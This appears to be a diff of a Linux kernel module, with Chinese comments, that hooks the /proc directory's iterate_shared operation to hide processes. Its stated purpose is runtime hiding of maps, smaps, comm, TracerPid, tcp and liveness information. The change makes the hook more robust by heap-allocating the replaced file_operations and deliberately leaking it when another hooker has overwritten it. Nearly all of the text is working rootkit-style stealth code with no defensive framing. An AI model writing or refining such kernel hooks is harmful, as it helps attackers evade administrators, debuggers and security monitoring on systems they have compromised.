@@ -1194,7 +1194,7 @@ module_param(on_hide_proc, bool, 0644);
  */
 static struct inode *proc_inode_bak;
 static const struct file_operations *proc_fops_bak;
-static struct file_operations proc_fops_own;
+static struct file_operations *proc_fops_own;
 static struct dir_context *proc_ctx_bak;
 
 /* 这两个实现挂在文件后半段（pid 表在 1318、词表匹配在 1437），
@@ -1264,9 +1264,15 @@ static int hidepro_init(void)
 		return -EINVAL;
 	}
 
-	proc_fops_own = *proc_fops_bak;
-	proc_fops_own.iterate_shared = my_iterate_shared;
-	proc_inode_bak->i_fop = &proc_fops_own;
+	proc_fops_own = kzalloc(sizeof(*proc_fops_own), GFP_KERNEL);
+	if (!proc_fops_own) {
+		on_hide_proc = false;
+		path_put(&p);
+		return -ENOMEM;
+	}
+	*proc_fops_own = *proc_fops_bak;
+	proc_fops_own->iterate_shared = my_iterate_shared;
+	proc_inode_bak->i_fop = proc_fops_own;
 
 	path_put(&p);
 	if (log_hits) pr_info(DRV ": /proc iterate_shared replaced (fops_bak=%px)\n", proc_fops_bak);
@@ -1284,11 +1290,18 @@ static void hidepro_exit(void)
 		 *
 		 * 所以先比一眼：还是我们的，才换回去；不是了，就不碰。
 		 */
-		if (proc_inode_bak->i_fop == &proc_fops_own) {
+		if (proc_inode_bak->i_fop == proc_fops_own) {
+			/* 还是我们的：还原并释放，不留残留 */
 			proc_inode_bak->i_fop = proc_fops_bak;
-			if (log_hits) pr_info(DRV ": /proc fops restored\n");
-		} else if (log_hits) {
-			pr_info(DRV ": /proc fops already replaced by others, skip restore\n");
+			kfree(proc_fops_own);
+			if (log_hits) pr_info(DRV ": /proc fops restored, own freed\n");
+		} else {
+			/* 被别人覆盖了：i_fop 已经指向它，但它的 fops_bak 很可能
+			 * 正指着我们这块内存。释放就是野指针，谁调谁崩。
+			 * 所以故意不释放 —— 一次泄漏 sizeof(struct file_operations)，
+			 * 换别人不崩。
+			 */
+			if (log_hits) pr_info(DRV ": /proc fops taken over, own leaked on purpose\n");
 		}
 	}
 	proc_inode_bak = NULL;
@@ -1670,4 +1683,4 @@ MODULE_LICENSE("GPL");
 
 MODULE_AUTHOR("local");
 MODULE_DESCRIPTION("runtime hide: maps/smaps/comm/TracerPid/tcp/tcp6/liveness");
-MODULE_VERSION("4.1");
+MODULE_VERSION("4.2");
